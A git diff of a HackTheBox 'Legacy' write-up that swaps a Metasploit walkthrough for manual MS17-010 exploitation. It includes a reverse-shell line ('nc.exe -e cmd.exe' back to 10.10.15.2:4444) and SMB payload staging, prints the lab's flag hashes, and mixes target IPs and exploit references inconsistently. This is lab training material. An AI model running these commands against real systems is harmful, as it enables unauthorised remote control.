@@ -1,8 +1,7 @@
 ---
 description: >-
-  Legacy HackTheBox Easy Windows machine writeup covering SMB Enumeration,
-  Eternalblue Exploitation (MS17-010) (Triple Z Exploit), with practical
-  enumeration, exploitation, foothold, and privilege escal
+  Legacy HackTheBox Easy Windows machine writeup covering SMB enumeration and
+  MS17-010 EternalBlue exploitation.
 icon: windows
 layout:
   width: default
@@ -42,100 +41,195 @@ tags:
 **Skills:**
 
 * SMB Enumeration
-* Eternalblue Exploitation (MS17-010) (Triple Z Exploit)
+* MS17-010 EternalBlue Exploitation (Triple Z Exploit)
 {% endhint %}
 
 ## Reconnaissance
 
-**Workspace Setup:**
+### Environment setup
 
-Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
+Create a working directory and initialize the environment.
 
-<figure><img src="../../../.gitbook/assets/image (2814).png" alt=""><figcaption></figcaption></figure>
-
-**VPN Connectivity Check**
-
-Check VPN connectivity to ensure stable communication with the target machine.
-
-<figure><img src="../../../.gitbook/assets/{C7AD8C76-D8C3-4F1F-AAEF-0474008C8C4C}.png" alt=""><figcaption></figcaption></figure>
-
-**Open Port Discovery with Nmap:**
-
-Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
-
+{% code overflow="wrap" %}
 ```bash
-nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.4 -oG allPorts
+mkdir Legacy
+cd Legacy
+mkt
 ```
+{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/{5F8482C0-7066-44AA-83BF-D49B0FEDE417}.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (701).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Open Port Analysis with extractPorts:**
+### Target configuration
 
-Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (135,139,445)
+Set the target and confirm that it responds as a Windows host.
 
-<figure><img src="../../../.gitbook/assets/{BD1E2AE5-B04D-4C5E-BC20-8C6FDDD104D2}.png" alt="" width="563"><figcaption></figcaption></figure>
-
-Port Version Scan with Nmap:
-
-Use Nmap to scan service versions and save the output in the "targeted" file:
-
+{% code overflow="wrap" %}
 ```bash
-nmap -sCV -p135,139,445 10.10.10.4 -oN targeted
+settarget 10.129.227.181 Legacy
+ping -c 1 10.129.227.181
 ```
+{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/{031F43E8-FAFD-4C91-B986-A335F8C8C367}.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (702).png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Eternalblue Exploitation - SMB (MS17-010)
+### Port scanning
 
-Nmap analysis tells us that the target server runs a version of Windows XP, allowing us to try to exploit the MS17-010 vulnerability.
+Scan all TCP ports for open services.
 
-We launch an Nmap scan to check the presence of this vulnerability:
+{% code overflow="wrap" %}
+```bash
+sudo nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.129.227.181 -oG allPorts
+```
+{% endcode %}
 
+<figure><img src="../../../.gitbook/assets/image (703).png" alt=""><figcaption></figcaption></figure>
+
+Extract the discovered ports from the scan output.
+
+{% code overflow="wrap" %}
+```bash
+extractPorts allPorts
+```
+{% endcode %}
+
+**Open ports:** `135`, `139`, and `445`.
+
+Review the identified services.
+
+<figure><img src="../../../.gitbook/assets/image (704).png" alt="" width="563"><figcaption></figcaption></figure>
+
+Run a targeted version and default-script scan. Port `445` exposes Microsoft-DS SMB.
+
+{% code overflow="wrap" %}
+```bash
+sudo nmap -sCV -p 135,139,445 10.129.227.181 -oN targeted
+```
+{% endcode %}
+
+<figure><img src="../../../.gitbook/assets/image (709).png" alt=""><figcaption></figcaption></figure>
+
+### SMB enumeration
+
+Attempt anonymous enumeration and authentication. Neither attempt succeeds.
+
+{% code overflow="wrap" %}
+```bash
+smbmap -H 10.129.227.181
+smbclient -L 10.129.227.181 -N
+```
+{% endcode %}
+
+<figure><img src="../../../.gitbook/assets/image (728).png" alt="" width="563"><figcaption></figcaption></figure>
+
+The operating system is identified as Windows 2000, an outdated Windows release.
+
+<figure><img src="../../../.gitbook/assets/image (729).png" alt="" width="548"><figcaption></figcaption></figure>
+
+### Vulnerability research
+
+Search for public SMB exploits affecting Windows 2000:
+
+`Windows 2000 LAN Manager exploit smb github`
+
+Several public scripts target vulnerabilities in this legacy Windows version.
+
+<figure><img src="../../../.gitbook/assets/image (739).png" alt=""><figcaption></figcaption></figure>
+
+Use this Exploit-DB resource for the Windows EternalBlue vulnerability.
+
+{% embed url="https://www.exploit-db.com/exploits/7132" %}
+
+Validate the vulnerability with an Nmap script scan.
+
+{% code overflow="wrap" %}
 ```bash
 nmap --script "vuln and safe" -p445 10.10.10.4 -oN smbScan
 ```
+{% endcode %}
 
-This scan confirms that the machine is vulnerable to MS17-010.
+The scan confirms that the target is vulnerable.
 
-<figure><img src="../../../.gitbook/assets/{95C9F748-3BDD-4108-A0C9-342FEA968B50}.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (753).png" alt=""><figcaption></figcaption></figure>
 
-### **Exploitation with Metasploit**
+### Exploitation
 
-We're looking for the feat in Metasploit:
+Use the following MS17-010 project.
 
-```
-msfconsole 
-search eternalblue 
-```
+{% embed url="https://github.com/worawit/ms17-010/" %}
 
-We select the first exploit listed:
+Edit the `zzzz` file.
 
-```
-use 1
-```
+Comment out the following line:
 
-<figure><img src="../../../.gitbook/assets/image (2815).png" alt=""><figcaption></figcaption></figure>
-
-We configure the options:
-
+{% code overflow="wrap" %}
 ```bash
-set RHOSTS 10.10.10.4
-set LHOST 10.10.14.50
-set LPORT 443
+#service_exec(conn, r'cmd /c copy c:\pwned.txt c:\pwned_exec.txt')
 ```
+{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/{F4CDB417-177D-4855-914B-48AF67C13A20}.png" alt="" width="563"><figcaption></figcaption></figure>
+Copy `nc.exe` into the working directory.
 
-Then we launch the feat:
+{% code overflow="wrap" %}
+```bash
+cp /usr/share/seclists/Web-Shells/FuzzDB/nc.exe .
+```
+{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/{682A1B28-A6D8-40E0-9CC3-C3ABB75BE752}.png" alt=""><figcaption></figcaption></figure>
+Share the current directory over SMB to transfer the binary.
 
-### Flag user.txt :)
+{% code overflow="wrap" %}
+```bash
+smbserver.py share $(pwd) -smb2support
+```
+{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/image (2816).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (759).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Flag root.txt :)
+Update the script with the SMB path and reverse-shell command below.
 
-<figure><img src="../../../.gitbook/assets/{35B688E4-5129-4A78-9119-421B07F014A8}.png" alt=""><figcaption></figcaption></figure>
+### Reverse shell
 
-<figure><img src="../../../.gitbook/assets/{06533222-3DFF-4AA6-AD44-F458E9BE2102}.png" alt="" width="514"><figcaption></figcaption></figure>
+Start a listener on port `4444`.
+
+{% code overflow="wrap" %}
+```bash
+rlwrap nc -nvlp 4444
+```
+{% endcode %}
+
+Replace the command in the script with:
+
+{% code overflow="wrap" %}
+```bash
+service_exec(conn, r'cmd.exe /c copy \\10.10.15.2\share\nc.exe C:\Windows\Temp\nc.exe && C:\Windows\Temp\nc.exe -e cmd.exe 10.10.15.2 4444')
+```
+{% endcode %}
+
+<figure><img src="../../../.gitbook/assets/image (760).png" alt=""><figcaption></figcaption></figure>
+
+### Flags
+
+Retrieve the user flag.
+
+{% code overflow="wrap" %}
+```bash
+type "C:\Documents and Settings\john\Desktop\user.txt"
+```
+{% endcode %}
+
+* e69af0e4f443de7e36876fda4ec7644f
+
+The shell also provides access to the Administrator flag.
+
+{% code overflow="wrap" %}
+```bash
+type "C:\Documents and Settings\Administrator\Desktop\root.txt"
+```
+{% endcode %}
+
+* 993442d258b0e0ec917cae9e695d5713
+
+<figure><img src="../../../.gitbook/assets/image (765).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (784).png" alt="" width="495"><figcaption></figcaption></figure>
